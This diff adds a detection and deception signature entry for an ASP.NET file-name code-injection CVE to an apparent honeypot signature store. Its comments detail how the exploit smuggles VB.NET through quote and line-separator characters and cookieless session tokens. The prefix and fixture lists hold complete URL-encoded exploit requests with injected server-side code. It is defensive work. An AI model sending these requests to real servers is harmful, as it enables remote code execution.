@@ -2838,3 +2838,383 @@ signatures:
             - /vdesk/
             - /VDESK/INDEX.PHP3
             - /Vdesk/Index.php3
+
+  # ── CVE-2026-142748 · NemesIIS ────────────────────────────────────────────────────────────
+  #
+  # ASP.NET compiles the *file name* it was asked for, so a request target is source code.
+  #
+  # A .NET Framework worker invokes its VB.NET compiler at request time: an .aspx page with no
+  # cached assembly becomes a compilation unit, and ASP.NET wraps the file it found in generated
+  # code that carries the path itself (`#ExternalSource("<the path>",1)`). The PoC puts executable
+  # VB inside a file name using characters Windows allows in a name but the parser does not: U+201C
+  # and U+201D close a string literal the generated code never opened, U+2028 ends that
+  # #ExternalSource line, and the `(X(A))` / `(S(a1b2c3d4))` in the path is an ASP.NET cookieless
+  # session token that needs no cookie to be honoured. The injected `Shared Sub New` runs before
+  # ASP.NET raises its own "leading .." error, so the request both executes and 400s.
+  #
+  # Why a signature rather than a patch (63030's and 120705's rule). The vendor fixes this in .NET
+  # Framework - servicing a framework on every Windows box is the T0 question; this entry is the T1
+  # virtual patch that answers the probe while the patch ring fills. The signature does not stop
+  # the RCE on an unpatched host that gets the request some other way; it turns the attacker's
+  # confirmation request into a lie (vuln arm: `NEMESIIS-RCE:<hostname>` and `X-NemesIIS:<nonce>`;
+  # patched arm: IIS's own 11-byte `Bad Request`) so the attacker cannot tell a 4.8 box from a
+  # patched one from a fake one.
+  #
+  # Where the fingerprint comes from. The reference implementation builds its path from constants
+  # (`_UNIVERSAL_BODY`, `WINSXS_DIRS`, `path_universal()`), so every URI in this entry is generated
+  # by `lab/dotnet-142748/gen_store_entry.py` from that vendored file rather than retyped -
+  # 119618's and 120705's rule that the pattern must come from the tool that produces the traffic.
+  # The same script's output also feeds `lab/dotnet-142748/build-vhost.py`, so the entry and the
+  # victim are one list (63030's rule) and the A/B harness walks the same strings the store proves.
+  #
+  # Three variants, split by where the injection sits, because one regex cannot hold all three
+  # without lying:
+  #   aspnet_webadmin_vb_page    the carrier file itself - the Web Administration Tool's
+  #                              default.aspx, in all 46 WinSxS directory spellings plus the four
+  #                              non-WinSxS roots Microsoft ships that tool under. tier 2: on a
+  #                              patched host this file is real traffic, and the 404-variant lesson
+  #                              from 87887 is that a pattern which also matches the legitimate file
+  #                              cannot be inline.
+  #   cookieless_vb_injection    the exploit request - the cookieless token carrying the injected
+  #                              source. tier 1: nothing legitimate asks for
+  #                              `/defaultpages/(S(a1b2c3d4))/a%22b.aspx`, so it can be claimed.
+  #   quoted_aspx_filename       the general rule Akamai publishes for this CVE - any .aspx whose
+  #                              name carries a quote or a line separator, before or after the
+  #                              extension. tier 1 and 3: it is a superset of the second variant and
+  #                              the cheapest thing to enforce, but it is not the whole exploit.
+  #
+  # What this entry does not claim. The 46 WinSxS names are the reference's list for
+  # Server 2016/2019/2022/2025 and Windows 10/8.1/8 plus the offline installers; only the six the
+  # lab pair and the .NET Framework reference pair stand for are labelled with a build, and the
+  # other 40 are covered by the regex without being asserted as tested. The reference PoC's own
+  # header says so in as many words ("not tested here") and `next` carries the rest.
+  - id: CVE-2026-142748
+    cve: CVE-2026-142748
+    title: ASP.NET compiles the quoted file name in a cookieless request path into VB.NET and runs it
+    source: https://github.com/dinosn/CVE-2026-142748
+    class: exploit
+    # `app`, not `protocol`: the code that runs is ASP.NET's, behind IIS. A rewrite match on these
+    # paths is a virtual patch (docs/spec/DETECTION-INPUTS.md §3a: app-layer = mitigation *and*
+    # deception), which is why this entry can be enforced at tier 1 while a protocol-layer CVE of
+    # the same CVSS is only ever logged.
+    vuln_layer: app
+    response_profile_default: slow_404_app_shaped
+    verdict_to_report: vulnerable
+    applies_to: [all]
+    # No fp_guard: a host that really serves /aspnet_webadmin/default.aspx is a Windows IIS box,
+    # and this lab hosts fake surfaces, not a real one (87887's lesson is that fp_guard is for real
+    # local paths, of which there are none here).
+    fp_guard: []
+    ttl: 259200
+    added: 2026-12-10
+    review_by: 2026-12-30          # the KEV remediation date (listed 2026-12-09), not the half-year
+                                   # default - 139934's and 87887's rule
+    evidence_max_bytes: 512
+    variants:
+
+      # --------------------------------------------------------------------------
+      - name: aspnet_webadmin_vb_page
+        # The carrier: the file the CVE compiles, in every path spelling that reaches it. The 46
+        # WinSxS directory names come from the reference PoC's list (the file version inside the name
+        # is what its FIXED_BUILDS table compares against); the four non-WinSxS roots are the same
+        # tool shipped under other names, each in both casings, because Apache's REQUEST_URI is
+        # byte-exact and a case-folded pair is two facts (120705's PR #63 rule).
+        # 
+        # tier 2 only, deliberately: on a patched host this file exists and is served, so claiming it
+        # inline would answer a legitimate request with a deception (87887's .aspx/.ashx lesson). The
+        # lab answers it from disk on both arms; the detection is the log line, not the block.
+        tier: [2]
+        match:
+          uri_regex: '^/(?:[Ww][Ii][Nn][Dd][Oo][Ww][Ss]/[Ww][Ii][Nn][Ss][Xx][Ss]/[A-Za-z0-9._~-]*[Aa][Ss][Pp][Nn][Ee][Tt][A-Za-z0-9._~-]*|[Aa][Ss][Pp][Nn][Ee][Tt][A-Za-z0-9._~-]*|[Dd][Ee][Ff][Aa][Uu][Ll][Tt][Pp][Aa][Gg][Ee][Ss])(?:/[A-Za-z0-9._~-]+)*/[Dd]efault\.[Aa][Ss][Pp][Xx](?:[/\\.][A-Za-z0-9._~/\\-]*)?(?:\?.*)?$'
+        # bin/render-gateway-detection.py:188 requires every declared prefix to be a
+        # literal prefix of a positive fixture of this variant, so the list is the
+        # fixture list, deduplicated and sorted (the way CVE-2026-139934's reads).
+        gateway_prefixes:
+          - '/ASPNET_Client/System_Web/4_0_30319/Default.aspx'
+          - '/ASPNET_WEBADMIN/Default.ASPX'
+          - '/ASPNET_WebAdministration/Default.aspx'
+          - '/ASPNET_WebFramework/Default.aspx'
+          - '/DefaultPages/Default.aspx'
+          - '/Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.10608.17020_none_1eac954140ba2ec0/default.aspx'
+          - '/Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.14305.0_none_b50de10ff887351c/default.aspx'
+          - '/Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.14320.17035_none_6ce2ccfb28865649/default.aspx'
+          - '/Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.14928.17072_none_0d13972d879bc28a/default.aspx'
+          - '/Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15552.17062_none_145a37d52c8d6cc5/default.aspx'
+          - '/Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15713.0_none_a5d8238806c983c2/default.aspx'
+          - '/Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15744.161_none_9c8db9a4a9f36602/default.aspx'
+          - '/Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_a7c19c2403ed1c0f/default.aspx'
+          - '/Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_a7bb9f8a03f27cbe/default.aspx'
+          - '/Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15912.0_none_a9a412720117039d/default.aspx'
+          - '/Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15920.100_none_9e7d724a3f25ca75/default.aspx'
+          - '/Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9232.17020_none_af63048d2745eb39/default.aspx'
+          - '/Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9248.17035_none_b071d561265248e8/default.aspx'
+          - '/Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9264.16426_none_b4cdce7d1f5b96c5/default.aspx'
+          - '/Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9280.16462_none_b92f3d69185fdf13/default.aspx'
+          - '/Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9296.16561_none_ba3d967f176c89f6/default.aspx'
+          - '/Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9632.17020_none_d01e399fa2734fbd/default.aspx'
+          - '/Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9648.17035_none_d12d0a73a17fad6c/default.aspx'
+          - '/Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9664.16426_none_d589038f9a88fb49/default.aspx'
+          - '/Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9680.16462_none_d9ea727b938d4397/default.aspx'
+          - '/Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9696.16561_none_daf8cb919299ee7a/default.aspx'
+          - '/Windows/WinSxS/arm64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_a7bb9ee803f27e02/default.aspx'
+          - '/Windows/WinSxS/arm64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15912.0_none_a9a411d0011704e1/default.aspx'
+          - '/Windows/WinSxS/arm64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15920.100_none_9e7d71a83f25cbb9/default.aspx'
+          - '/Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.10608.17020_none_6659cc18553657c6/default.aspx'
+          - '/Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.14305.0_none_fcbb17e70d035e22/default.aspx'
+          - '/Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.14320.17035_none_b49003d23d027f4f/default.aspx'
+          - '/Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.14928.17072_none_54c0ce049c17eb90/default.aspx'
+          - '/Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15552.17062_none_5c076eac410995cb/default.aspx'
+          - '/Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15713.0_none_ed855a5f1b45acc8/default.aspx'
+          - '/Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15744.161_none_e43af07bbe6f8f08/default.aspx'
+          - '/Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15744.551_none_e43af837be6f8353/default.aspx'
+          - '/Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515/default.aspx'
+          - '/Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_ef68d661186ea5c4/default.aspx'
+          - '/Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15912.0_none_f151494915932ca3/default.aspx'
+          - '/Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15920.100_none_e62aa92153a1f37b/default.aspx'
+          - '/Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9232.17020_none_f7103b643bc2143f/default.aspx'
+          - '/Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9248.17035_none_f81f0c383ace71ee/default.aspx'
+          - '/Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9264.16426_none_fc7b055433d7bfcb/default.aspx'
+          - '/Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9280.16462_none_00dc74402cdc0819/default.aspx'
+          - '/Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9296.16561_none_01eacd562be8b2fc/default.aspx'
+          - '/Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9632.17020_none_17cb7076b6ef78c3/default.aspx'
+          - '/Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9648.17035_none_18da414ab5fbd672/default.aspx'
+          - '/Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9664.16426_none_1d363a66af05244f/default.aspx'
+          - '/Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9680.16462_none_2197a952a8096c9d/default.aspx'
+          - '/Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9696.16561_none_22a60268a7161780/default.aspx'
+          - '/aspnet_client/system_web/4_0_30319/default.aspx'
+          - '/aspnet_webadmin/default.aspx'
+          - '/aspnet_webframework/default.aspx'
+          - '/aspnetwebadministration/default.aspx'
+          - '/defaultpages/default.aspx'
+          - '/windows/winsxs/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_a7c19c2403ed1c0f/default.aspx'
+          - '/windows/winsxs/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.10608.17020_none_6659cc18553657c6/default.aspx'
+          - '/windows/winsxs/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.14320.17035_none_b49003d23d027f4f/default.aspx'
+          - '/windows/winsxs/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15713.0_none_ed855a5f1b45acc8/default.aspx'
+          - '/windows/winsxs/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515/default.aspx'
+          - '/windows/winsxs/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15912.0_none_f151494915932ca3/default.aspx'
+        response_profile: slow_404_app_shaped
+        verdict_to_report: vulnerable
+        tests:
+          negative:
+            - '/'
+            - '/index.html'
+            - '/default.htm'
+            - '/site/assets/main.css'
+            - '/aspnet_client/system_web/4_0_30319/web.config'
+            - '/ASPNET_Client/System_Web/4_0_30319/Web.Config'
+            - '/Windows/WinSxS/x86_microsoft-windows-shell32_31bf3856ad364e35_6.3.9600.16384_none_1234567890abcdef/app.ico'
+            - '/Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515/web.config'
+            - '/Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515/default.asax'
+            - '/sites/fleet/SitePages/Home.aspx'
+            - '/_layouts/15/start.aspx'
+            - '/a%22b.aspx'
+          positive:
+            - '/Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15713.0_none_ed855a5f1b45acc8/default.aspx'
+            - '/Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.14305.0_none_fcbb17e70d035e22/default.aspx'
+            - '/Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515/default.aspx'
+            - '/Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15912.0_none_f151494915932ca3/default.aspx'
+            - '/Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15920.100_none_e62aa92153a1f37b/default.aspx'
+            - '/Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_ef68d661186ea5c4/default.aspx'
+            - '/Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15744.161_none_e43af07bbe6f8f08/default.aspx'
+            - '/Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15744.551_none_e43af837be6f8353/default.aspx'
+            - '/Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15552.17062_none_5c076eac410995cb/default.aspx'
+            - '/Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.14928.17072_none_54c0ce049c17eb90/default.aspx'
+            - '/Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.14320.17035_none_b49003d23d027f4f/default.aspx'
+            - '/Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.10608.17020_none_6659cc18553657c6/default.aspx'
+            - '/Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9696.16561_none_22a60268a7161780/default.aspx'
+            - '/Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9680.16462_none_2197a952a8096c9d/default.aspx'
+            - '/Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9664.16426_none_1d363a66af05244f/default.aspx'
+            - '/Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9648.17035_none_18da414ab5fbd672/default.aspx'
+            - '/Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9632.17020_none_17cb7076b6ef78c3/default.aspx'
+            - '/Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9296.16561_none_01eacd562be8b2fc/default.aspx'
+            - '/Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9280.16462_none_00dc74402cdc0819/default.aspx'
+            - '/Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9264.16426_none_fc7b055433d7bfcb/default.aspx'
+            - '/Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9248.17035_none_f81f0c383ace71ee/default.aspx'
+            - '/Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9232.17020_none_f7103b643bc2143f/default.aspx'
+            - '/Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15713.0_none_a5d8238806c983c2/default.aspx'
+            - '/Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.14305.0_none_b50de10ff887351c/default.aspx'
+            - '/Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_a7c19c2403ed1c0f/default.aspx'
+            - '/Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15912.0_none_a9a412720117039d/default.aspx'
+            - '/Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15920.100_none_9e7d724a3f25ca75/default.aspx'
+            - '/Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_a7bb9f8a03f27cbe/default.aspx'
+            - '/Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15744.161_none_9c8db9a4a9f36602/default.aspx'
+            - '/Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15552.17062_none_145a37d52c8d6cc5/default.aspx'
+            - '/Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.14928.17072_none_0d13972d879bc28a/default.aspx'
+            - '/Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.14320.17035_none_6ce2ccfb28865649/default.aspx'
+            - '/Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.10608.17020_none_1eac954140ba2ec0/default.aspx'
+            - '/Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9696.16561_none_daf8cb919299ee7a/default.aspx'
+            - '/Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9680.16462_none_d9ea727b938d4397/default.aspx'
+            - '/Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9664.16426_none_d589038f9a88fb49/default.aspx'
+            - '/Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9648.17035_none_d12d0a73a17fad6c/default.aspx'
+            - '/Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9632.17020_none_d01e399fa2734fbd/default.aspx'
+            - '/Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9296.16561_none_ba3d967f176c89f6/default.aspx'
+            - '/Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9280.16462_none_b92f3d69185fdf13/default.aspx'
+            - '/Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9264.16426_none_b4cdce7d1f5b96c5/default.aspx'
+            - '/Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9248.17035_none_b071d561265248e8/default.aspx'
+            - '/Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9232.17020_none_af63048d2745eb39/default.aspx'
+            - '/Windows/WinSxS/arm64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15920.100_none_9e7d71a83f25cbb9/default.aspx'
+            - '/Windows/WinSxS/arm64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15912.0_none_a9a411d0011704e1/default.aspx'
+            - '/Windows/WinSxS/arm64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_a7bb9ee803f27e02/default.aspx'
+            - '/aspnet_webadmin/default.aspx'
+            - '/ASPNET_WEBADMIN/Default.ASPX'
+            - '/aspnet_webframework/default.aspx'
+            - '/ASPNET_WebFramework/Default.aspx'
+            - '/aspnetwebadministration/default.aspx'
+            - '/ASPNET_WebAdministration/Default.aspx'
+            - '/aspnet_client/system_web/4_0_30319/default.aspx'
+            - '/ASPNET_Client/System_Web/4_0_30319/Default.aspx'
+            - '/defaultpages/default.aspx'
+            - '/DefaultPages/Default.aspx'
+            - '/windows/winsxs/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.10608.17020_none_6659cc18553657c6/default.aspx'
+            - '/windows/winsxs/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.14320.17035_none_b49003d23d027f4f/default.aspx'
+            - '/windows/winsxs/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15713.0_none_ed855a5f1b45acc8/default.aspx'
+            - '/windows/winsxs/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515/default.aspx'
+            - '/windows/winsxs/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_a7c19c2403ed1c0f/default.aspx'
+            - '/windows/winsxs/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15912.0_none_f151494915932ca3/default.aspx'
+
+      # --------------------------------------------------------------------------
+      - name: cookieless_vb_injection
+        # The request: a cookieless session token - `(X(A))` or `(S<'8 hex'>)` - carrying the injected
+        # VB source between the token and the carrier path. The token is what makes the payload
+        # survive: ASP.NET honours a path token in place of a cookie, so the injected name is the page
+        # it resolves. `/sites/fleet/` and `/docs/` are the same request under an application path,
+        # the way CVE-2026-130196 declares `/sites/fleet/_trust/default.aspx` next to the root form.
+        # 
+        # The negative set is the part that took the work: `(Z(A))` and `S(A)` are not token shapes,
+        # `/defaultpages/(S(a1b2c3d4))/web.config` is a config file (no compiler, so the marker is
+        # absent - the reference's own false-positive control), and the bare carrier path has no
+        # token in it at all.
+        tier: [1, 2]
+        match:
+          uri_regex: '^(?:[A-Za-z0-9._~/-]*/)?(?:\(X\(A\)\)|\([Ss]\([0-9A-Fa-f]{8}\)\))[/:][^\?]*(?:%22|%2522|"|%[Ee]2%80%9[CcDd]|%[Ee]2%80%[Aa]8)[^\?]*(?:\?.*)?$'
+        # bin/render-gateway-detection.py:188 requires every declared prefix to be a
+        # literal prefix of a positive fixture of this variant, so the list is the
+        # fixture list, deduplicated and sorted (the way CVE-2026-139934's reads).
+        gateway_prefixes:
+          - '/(X(A))/:%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub%E2%80%A8Shared%20Sub%20New%E2%80%A8Dim%20r=HttpContext.Current.Response%E2%80%A8r.Write(%E2%80%9CNEMESIIS-R%E2%80%9D)%E2%80%A8r.Write(%E2%80%9CCE:%E2%80%9D)%E2%80%A8r.Write(System.Environment.MachineName)%E2%80%A8r.Headers(%E2%80%9CX-NemesIIS%E2%80%9D)=%E2%80%9C1a2b3c4d%E2%80%9D%E2%80%A8r.Flush%E2%80%A8r.End%E2%80%A8End%20Sub%E2%80%A8Sub%20R(__ctrl)%E2%80%A8%23Const%20P=1%E2%80%A8%23EndIf%E2%80%A8''/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.10608.17020_none_6659cc18553657c6/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\..\..\..\..\..\..\..\..\..\..\..\..\..\..?x'
+          - '/(X(A))/:%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub%E2%80%A8Shared%20Sub%20New%E2%80%A8Dim%20r=HttpContext.Current.Response%E2%80%A8r.Write(%E2%80%9CNEMESIIS-R%E2%80%9D)%E2%80%A8r.Write(%E2%80%9CCE:%E2%80%9D)%E2%80%A8r.Write(System.Environment.MachineName)%E2%80%A8r.Headers(%E2%80%9CX-NemesIIS%E2%80%9D)=%E2%80%9C1a2b3c4d%E2%80%9D%E2%80%A8r.Flush%E2%80%A8r.End%E2%80%A8End%20Sub%E2%80%A8Sub%20R(__ctrl)%E2%80%A8%23Const%20P=1%E2%80%A8%23EndIf%E2%80%A8''/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.14320.17035_none_b49003d23d027f4f/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\..\..\..\..\..\..\..\..\..\..\..\..\..\..?x'
+          - '/(X(A))/:%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub%E2%80%A8Shared%20Sub%20New%E2%80%A8Dim%20r=HttpContext.Current.Response%E2%80%A8r.Write(%E2%80%9CNEMESIIS-R%E2%80%9D)%E2%80%A8r.Write(%E2%80%9CCE:%E2%80%9D)%E2%80%A8r.Write(System.Environment.MachineName)%E2%80%A8r.Headers(%E2%80%9CX-NemesIIS%E2%80%9D)=%E2%80%9C1a2b3c4d%E2%80%9D%E2%80%A8r.Flush%E2%80%A8r.End%E2%80%A8End%20Sub%E2%80%A8Sub%20R(__ctrl)%E2%80%A8%23Const%20P=1%E2%80%A8%23EndIf%E2%80%A8''/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15713.0_none_ed855a5f1b45acc8/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\..\..\..\..\..\..\..\..\..\..\..\..\..\..?x'
+          - '/(X(A))/:%E2%80%9D,1)%E2%80%A8%23If%20P=0%E2%80%A8End%20Sub%E2%80%A8Shared%20Sub%20New%E2%80%A8Dim%20r=HttpContext.Current.Response%E2%80%A8r.Write(%E2%80%9CNEMESIIS-R%E2%80%9D)%E2%80%A8r.Write(%E2%80%9CCE:%E2%80%9D)%E2%80%A8r.Write(System.Environment.MachineName)%E2%80%A8r.Headers(%E2%80%9CX-NemesIIS%E2%80%9D)=%E2%80%9C1a2b3c4d%E2%80%9D%E2%80%A8r.Flush%E2%80%A8r.End%E2%80%A8End%20Sub%E2%80%A8Sub%20R(__ctrl)%E2%80%A8%23Const%20P=1%E2%80%A8%23EndIf%E2%80%A8''/.../.../.../.../.../.../.../.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515/default.aspx/ssssssssssssssssssssssssssssssssssssssssss/..?\..\..\..\..\..\..\..\..\..\..\..\..\..\..?x'
+          - '/defaultpages/(S(a1b2c3d4))/a"b.aspx'
+          - '/defaultpages/(S(a1b2c3d4))/a%22b.aspx'
+          - '/defaultpages/(S(deadbeef))/a%22b.aspx'
+          - '/defaultpages/(s(a1b2c3d4))/a%22b.aspx'
